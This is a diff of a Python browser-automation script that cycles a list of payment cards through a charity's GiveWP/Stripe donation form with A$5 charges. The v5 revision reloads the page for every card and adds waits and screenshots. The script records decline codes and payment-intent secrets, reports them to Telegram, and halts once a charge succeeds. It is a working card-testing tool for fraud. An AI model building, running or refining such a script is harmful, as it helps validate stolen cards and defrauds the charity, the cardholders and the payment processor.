@@ -1,8 +1,7 @@
 #!/usr/bin/env python3
 # ============================================================
-#  khair_test.py — v4
-#  Fixed: 3 separate Stripe iframes (card / expiry / cvc)
-#  + waits longer, slower typing, no extra clicks
+#  khair_test.py — v5
+#  Fixed: wait 5s after click, screenshot on confirm, reload for next card
 # ============================================================
 
 import os
@@ -77,8 +76,42 @@ async def shot(page, name, caption=""):
         log(f"shot err: {e}")
 
 
+async def find_stripe_iframes(page):
+    card = exp = cvc = None
+    for f in page.frames:
+        try:
+            if card is None and await f.locator('input[name="cardNumber"], input[autocomplete="cc-number"]').count() > 0:
+                card = f
+            if exp is None and await f.locator('input[name="cardExpiry"], input[autocomplete="cc-exp"]').count() > 0:
+                exp = f
+            if cvc is None and await f.locator('input[name="cardCvc"], input[autocomplete="cc-csc"]').count() > 0:
+                cvc = f
+        except Exception:
+            continue
+    return card, exp, cvc
+
+
+async def type_in(page, frame, selectors, value):
+    for sel in selectors:
+        try:
+            loc = frame.locator(sel).first
+            if await loc.count() > 0:
+                await loc.click()
+                await page.wait_for_timeout(300)
+                await page.keyboard.press("Control+A")
+                await page.keyboard.press("Delete")
+                await page.wait_for_timeout(200)
+                await page.keyboard.type(value, delay=100)
+                await page.keyboard.press("Tab")
+                await page.wait_for_timeout(400)
+                return True
+        except Exception:
+            continue
+    return False
+
+
 async def main():
-    await tg_send_text("🚀 Khair v4 — 3 iframes fix")
+    await tg_send_text("🚀 Khair v5 — wait 5s + screenshot on confirm + reload for next card")
     log("start")
 
     async with async_playwright() as pw:
@@ -140,21 +173,47 @@ async def main():
                                 captured["pi_id"] = j["id"]
                                 captured["client_secret"] = j.get("client_secret", "")
                                 log(f"✓ CREATE pi={j['id']} amount={j.get('amount')} {j.get('currency')}")
-                                await tg_send_text(f"✓ CREATE pi\npi: {j['id']}\namount: {j.get('amount')} {j.get('currency')}\nsecret: {j.get('client_secret','')[:60]}...\ndesc: {j.get('description')}")
+                                await tg_send_text(
+                                    f"✓ CREATE pi\n"
+                                    f"pi: {j['id']}\n"
+                                    f"amount: {j.get('amount')} {j.get('currency')}\n"
+                                    f"secret: {j.get('client_secret','')[:60]}...\n"
+                                    f"desc: {j.get('description')}"
+                                )
                         except Exception:
                             pass
+
                     if "api.stripe.com/v1/payment_intents" in url and "/confirm" in url:
                         txt = await resp.text()
                         confirm_responses.append({"status": resp.status, "body": txt[:2000]})
+                        # screenshot فوراً بعد ما confirm يرد
+                        try:
+                            await shot(page, f"confirm_{len(confirm_responses)}",
+                                       f"confirm #{len(confirm_responses)} (status {resp.status})")
+                        except Exception as e:
+                            log(f"shot confirm err: {e}")
                         try:
                             j = json.loads(txt)
                             if "error" in j:
                                 err = j["error"]
                                 log(f"✓ CONFIRM ERROR: {err.get('code')} / {err.get('decline_code')} / {err.get('message')}")
-                                await tg_send_text(f"✓ CONFIRM ERROR ({resp.status})\ncode: {err.get('code')}\ndecline: {err.get('decline_code')}\nmsg: {err.get('message')}\npi: {err.get('payment_intent', {}).get('id')}\nstatus: {err.get('payment_intent', {}).get('status')}")
+                                await tg_send_text(
+                                    f"✓ CONFIRM ERROR ({resp.status})\n"
+                                    f"code: {err.get('code')}\n"
+                                    f"decline: {err.get('decline_code')}\n"
+                                    f"msg: {err.get('message')}\n"
+                                    f"pi: {err.get('payment_intent', {}).get('id')}\n"
+                                    f"status: {err.get('payment_intent', {}).get('status')}"
+                                )
                             else:
-                                log(f"✓ CONFIRM OK: status={j.get('status')} pi={j.get('id')}")
-                                await tg_send_text(f"✓ CONFIRM OK ({resp.status})\npi: {j.get('id')}\nstatus: {j.get('status')}\namount: {j.get('amount')} {j.get('currency')}")
+                                status = j.get("status")
+                                log(f"✓ CONFIRM OK: status={status} pi={j.get('id')}")
+                                await tg_send_text(
+                                    f"✓ CONFIRM OK ({resp.status})\n"
+                                    f"pi: {j.get('id')}\n"
+                                    f"status: {status}\n"
+                                    f"amount: {j.get('amount')} {j.get('currency')}"
+                                )
                         except Exception:
                             await tg_send_text(f"✓ CONFIRM raw: {txt[:500]}")
                 except Exception as e:
@@ -163,173 +222,128 @@ async def main():
             page.on("request", on_request)
             page.on("response", on_response)
 
-            # OPEN
-            log("opening page")
-            await page.goto(KHAIR_URL, wait_until="domcontentloaded", timeout=60000)
-            await page.wait_for_timeout(8000)
-            await shot(page, "01_loaded", "01 — loaded")
-
-            # FIND GIVEWP FRAME
-            log("finding GiveWP frame...")
-            give_frame = None
-            for _ in range(40):
-                for f in page.frames:
-                    if "givewp-route=donation-form-view" in (f.url or ""):
-                        give_frame = f
-                        break
-                if give_frame:
-                    break
-                await page.wait_for_timeout(500)
-
-            if not give_frame:
-                await tg_send_text("❌ GiveWP iframe not found")
-                return
-            log(f"✓ GiveWP iframe")
-            await page.wait_for_timeout(4000)
-            await shot(page, "02_form_loaded", "02 — form loaded")
-
-            # ─────────── STEP 1: AMOUNT (5) ───────────
-            log("fill amount = 5")
-            # ابحث عن زر A$5 — أو input
-            amt_done = False
-            for sel in ['button:has-text("A$5")', 'label:has-text("A$5")',
-                        'input[placeholder*="custom" i]', 'input[placeholder*="amount" i]',
-                        'input[type="number"]']:
-                try:
-                    loc = give_frame.locator(sel).first
-                    if await loc.count() > 0:
-                        await loc.scroll_into_view_if_needed()
-                        await loc.click()
-                        await give_frame.wait_for_timeout(400)
-                        if sel.startswith("input"):
-                            await loc.fill("")
-                            await loc.type("5", delay=100)
-                        amt_done = True
-                        log(f"✓ amount: {sel}")
-                        break
-                except Exception:
-                    continue
-            if not amt_done:
-                log("⚠ amount — trying input[type=number]")
-                try:
-                    inp = give_frame.locator('input[type="number"]').first
-                    if await inp.count() > 0:
-                        await inp.fill("5")
-                        amt_done = True
-                except Exception:
-                    pass
-            await give_frame.wait_for_timeout(1500)
-
-            # ─────────── STEP 2: NAME + EMAIL ───────────
-            log("fill name + email")
-            for sel, val in [('input[name="firstName"]', DONOR["first_name"]),
-                             ('input[name="lastName"]', DONOR["last_name"]),
-                             ('input[name="email"]', DONOR["email"])]:
-                try:
-                    loc = give_frame.locator(sel).first
-                    if await loc.count() > 0:
-                        await loc.click()
-                        await give_frame.wait_for_timeout(100)
-                        await loc.fill("")
-                        await loc.type(val, delay=60)
-                        log(f"✓ {sel}")
-                except Exception as e:
-                    log(f"fill {sel} err: {e}")
-            await page.wait_for_timeout(2000)
-            await shot(page, "03_filled", "03 — amount + name + email")
-
-            # ─────────── STEP 3: WAIT FOR STRIPE PAYMENT ELEMENT ───────────
-            log("wait for Stripe Payment Element...")
-            await page.wait_for_timeout(5000)
-            await shot(page, "04_stripe_wait", "04 — Stripe waiting")
-
-            # find all 3 iframes
-            async def find_stripe_iframes():
-                card = exp = cvc = None
-                for f in page.frames:
-                    try:
-                        if card is None and await f.locator('input[name="cardNumber"], input[autocomplete="cc-number"]').count() > 0:
-                            card = f
-                        if exp is None and await f.locator('input[name="cardExpiry"], input[autocomplete="cc-exp"]').count() > 0:
-                            exp = f
-                        if cvc is None and await f.locator('input[name="cardCvc"], input[autocomplete="cc-csc"]').count() > 0:
-                            cvc = f
-                    except Exception:
-                        continue
-                return card, exp, cvc
-
-            card_frame = exp_frame = cvc_frame = None
-            for attempt in range(60):  # 60s
-                card_frame, exp_frame, cvc_frame = await find_stripe_iframes()
-                if card_frame and exp_frame and cvc_frame:
-                    log(f"✓ Stripe iframes: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
-                    await tg_send_text(f"✓ Stripe iframes found: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
-                    break
-                if attempt % 10 == 0:
-                    log(f"waiting stripe... card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
-                if attempt == 30:
-                    await shot(page, "05_stripe_waiting", "05 — waiting stripe")
-                await page.wait_for_timeout(1000)
-
-            if not (card_frame and exp_frame and cvc_frame):
-                log("❌ Stripe iframes not found")
-                await tg_send_text(f"❌ Stripe iframes missing: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
-                for f in page.frames:
-                    await tg_send_text(f"frame: {f.url[:150]}")
-                await shot(page, "05_no_stripe", "05 — no stripe")
-                return
-
-            await page.wait_for_timeout(2000)
-            await shot(page, "05_stripe_ready", "05 — stripe ready")
-
-            # ─────────── PROCESS CARDS ───────────
+            # ═══════════════════ CARD LOOP ═══════════════════
             for card_idx, card_full in enumerate(TEST_CARDS):
                 parts = card_full.split("|")
                 cc, mm, yy, cvv = parts[0], parts[1], parts[2][-2:], parts[3]
                 log(f"\n=== CARD {card_idx+1}: {cc[:6]}****{cc[-4:]} ===")
                 await tg_send_text(f"\n=== CARD {card_idx+1}: {cc[:6]}****{cc[-4:]} ===")
 
-                # refresh frames
-                card_frame, exp_frame, cvc_frame = await find_stripe_iframes()
+                # ═══════════════════ RELOAD PAGE ═══════════════════
+                log(f"card {card_idx+1} — loading page")
+                await page.goto(KHAIR_URL, wait_until="domcontentloaded", timeout=60000)
+                await page.wait_for_timeout(8000)
+                await shot(page, f"01_card{card_idx+1}_loaded", f"01 — card {card_idx+1} loaded")
+
+                # ═══════════════════ FIND GIVEWP FRAME ═══════════════════
+                log("finding GiveWP frame...")
+                give_frame = None
+                for _ in range(40):
+                    for f in page.frames:
+                        if "givewp-route=donation-form-view" in (f.url or ""):
+                            give_frame = f
+                            break
+                    if give_frame:
+                        break
+                    await page.wait_for_timeout(500)
+
+                if not give_frame:
+                    await tg_send_text("❌ GiveWP iframe not found")
+                    continue
+                log("✓ GiveWP iframe")
+                await page.wait_for_timeout(4000)
+                await shot(page, f"02_card{card_idx+1}_form", f"02 — card {card_idx+1} form")
+
+                # ═══════════════════ STEP 1: AMOUNT (5) ═══════════════════
+                log("fill amount = 5")
+                amt_done = False
+                for sel in ['button:has-text("A$5")', 'label:has-text("A$5")',
+                            'input[placeholder*="custom" i]', 'input[placeholder*="amount" i]',
+                            'input[type="number"]']:
+                    try:
+                        loc = give_frame.locator(sel).first
+                        if await loc.count() > 0:
+                            await loc.scroll_into_view_if_needed()
+                            await loc.click()
+                            await give_frame.wait_for_timeout(400)
+                            if sel.startswith("input"):
+                                await loc.fill("")
+                                await loc.type("5", delay=100)
+                            amt_done = True
+                            log(f"✓ amount: {sel}")
+                            break
+                    except Exception:
+                        continue
+                if not amt_done:
+                    try:
+                        inp = give_frame.locator('input[type="number"]').first
+                        if await inp.count() > 0:
+                            await inp.fill("5")
+                            amt_done = True
+                    except Exception:
+                        pass
+                await give_frame.wait_for_timeout(1500)
+
+                # ═══════════════════ STEP 2: NAME + EMAIL ═══════════════════
+                log("fill name + email")
+                for sel, val in [('input[name="firstName"]', DONOR["first_name"]),
+                                 ('input[name="lastName"]', DONOR["last_name"]),
+                                 ('input[name="email"]', DONOR["email"])]:
+                    try:
+                        loc = give_frame.locator(sel).first
+                        if await loc.count() > 0:
+                            await loc.click()
+                            await give_frame.wait_for_timeout(100)
+                            await loc.fill("")
+                            await loc.type(val, delay=60)
+                            log(f"✓ {sel}")
+                    except Exception as e:
+                        log(f"fill {sel} err: {e}")
+                await page.wait_for_timeout(2000)
+                await shot(page, f"03_card{card_idx+1}_filled", f"03 — card {card_idx+1} form filled")
+
+                # ═══════════════════ STEP 3: WAIT FOR STRIPE ═══════════════════
+                log("wait for Stripe Payment Element...")
+                await page.wait_for_timeout(5000)
+
+                card_frame = exp_frame = cvc_frame = None
+                for attempt in range(60):
+                    card_frame, exp_frame, cvc_frame = await find_stripe_iframes(page)
+                    if card_frame and exp_frame and cvc_frame:
+                        log(f"✓ Stripe iframes found: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
+                        break
+                    if attempt % 10 == 0:
+                        log(f"waiting stripe... card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
+                    await page.wait_for_timeout(1000)
+
                 if not (card_frame and exp_frame and cvc_frame):
-                    log("❌ frames lost")
-                    await tg_send_text("❌ stripe frames lost")
-                    break
+                    log("❌ Stripe iframes not found")
+                    await tg_send_text(f"❌ Stripe iframes missing: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
+                    for f in page.frames:
+                        await tg_send_text(f"frame: {f.url[:150]}")
+                    await shot(page, f"04_card{card_idx+1}_no_stripe", f"04 — card {card_idx+1} no stripe")
+                    continue
 
-                async def type_in(frame, selectors, value):
-                    for sel in selectors:
-                        try:
-                            loc = frame.locator(sel).first
-                            if await loc.count() > 0:
-                                await loc.click()
-                                await page.wait_for_timeout(300)
-                                await page.keyboard.press("Control+A")
-                                await page.keyboard.press("Delete")
-                                await page.wait_for_timeout(200)
-                                await page.keyboard.type(value, delay=100)
-                                await page.keyboard.press("Tab")
-                                await page.wait_for_timeout(400)
-                                return True
-                        except Exception:
-                            continue
-                    return False
+                await page.wait_for_timeout(2000)
+                await shot(page, f"04_card{card_idx+1}_stripe_ready", f"04 — card {card_idx+1} stripe ready")
 
-                ok1 = await type_in(card_frame,
+                # ═══════════════════ STEP 4: FILL CARD ═══════════════════
+                ok1 = await type_in(page, card_frame,
                     ['input[name="cardNumber"]', 'input[autocomplete="cc-number"]'], cc)
                 await page.wait_for_timeout(500)
-                ok2 = await type_in(exp_frame,
+                ok2 = await type_in(page, exp_frame,
                     ['input[name="cardExpiry"]', 'input[autocomplete="cc-exp"]'], f"{mm}/{yy}")
                 await page.wait_for_timeout(500)
-                ok3 = await type_in(cvc_frame,
+                ok3 = await type_in(page, cvc_frame,
                     ['input[name="cardCvc"]', 'input[autocomplete="cc-csc"]'], cvv)
                 await page.wait_for_timeout(500)
 
                 log(f"typed: card={ok1} exp={ok2} cvc={ok3}")
                 await tg_send_text(f"typed: card={ok1} exp={ok2} cvc={ok3}")
                 await page.wait_for_timeout(1500)
-                await shot(page, f"06_card{card_idx+1}_typed", f"06 — card {card_idx+1} typed")
+                await shot(page, f"05_card{card_idx+1}_typed", f"05 — card {card_idx+1} typed")
 
-                # click Donate Now
+                # ═══════════════════ STEP 5: CLICK DONATE NOW ═══════════════════
                 log("click Donate Now")
                 clicked = False
                 for sel in ['button[type="submit"]:has-text("Donate now")',
@@ -348,31 +362,50 @@ async def main():
 
                 if not clicked:
                     log("❌ donate btn not found")
-                    await shot(page, f"07_card{card_idx+1}_no_btn", "07 — no btn")
-                    break
+                    await shot(page, f"06_card{card_idx+1}_no_btn", f"06 — card {card_idx+1} no btn")
+                    continue
 
-                log("waiting confirm...")
-                await tg_send_text("⏳ waiting for confirm...")
+                # ═══════════════════ STEP 6: WAIT 5s BEFORE SCREENSHOT ═══════════════════
+                log("wait 5s before screenshot (confirm in flight)...")
+                await page.wait_for_timeout(5000)
+                await shot(page, f"06_card{card_idx+1}_after_click", f"06 — card {card_idx+1} after click (5s wait)")
+
+                # ═══════════════════ STEP 7: WAIT FOR CONFIRM RESPONSE ═══════════════════
+                log("waiting for confirm response (up to 60s)...")
+                await tg_send_text("⏳ waiting for confirm (60s)...")
                 before = len(confirm_responses)
-                for _ in range(120):
+                for i in range(120):
                     await page.wait_for_timeout(500)
                     if len(confirm_responses) > before:
+                        log(f"✓ confirm received at {i*500}ms")
                         break
+                    if i % 20 == 0 and i > 0:
+                        log(f"waiting... {i*500}ms")
+                        await shot(page, f"07_card{card_idx+1}_wait_{i*500}ms",
+                                   f"07 — card {card_idx+1} waiting ({i*500}ms)")
 
-                await shot(page, f"08_card{card_idx+1}_after", f"08 — after card {card_idx+1}")
+                # ═══════════════════ STEP 8: AFTER CONFIRM SCREENSHOT ═══════════════════
+                await page.wait_for_timeout(1000)
+                await shot(page, f"08_card{card_idx+1}_after_confirm", f"08 — card {card_idx+1} after confirm")
 
+                # ═══════════════════ STEP 9: CHECK RESULT ═══════════════════
                 cur_url = page.url or ""
                 if "givewp-receipt-id" in cur_url:
-                    log("✓ CHARGE")
+                    log("✓ CHARGE — receipt in URL")
                     await tg_send_text(f"✓ CHARGE — {cur_url[:200]}")
                     break
 
                 if len(confirm_responses) > before:
                     r = confirm_responses[-1]
+                    log(f"confirm: {r['status']}")
                     await tg_send_text(f"confirm #{card_idx+1} ({r['status']}):\n{r['body'][:800]}")
 
-                await page.wait_for_timeout(3000)
+                # ═══════════════════ STEP 10: NEXT CARD — RELOAD PAGE ═══════════════════
+                log(f"card {card_idx+1} done — reloading for card {card_idx+2}")
+                await tg_send_text(f"card {card_idx+1} done — reload for next")
+                await page.wait_for_timeout(2000)
 
+            # ═══════════════════ FINAL SUMMARY ═══════════════════
             summary = {
                 "pi_id": captured["pi_id"],
                 "client_secret": captured["client_secret"][:80] if captured["client_secret"] else None,
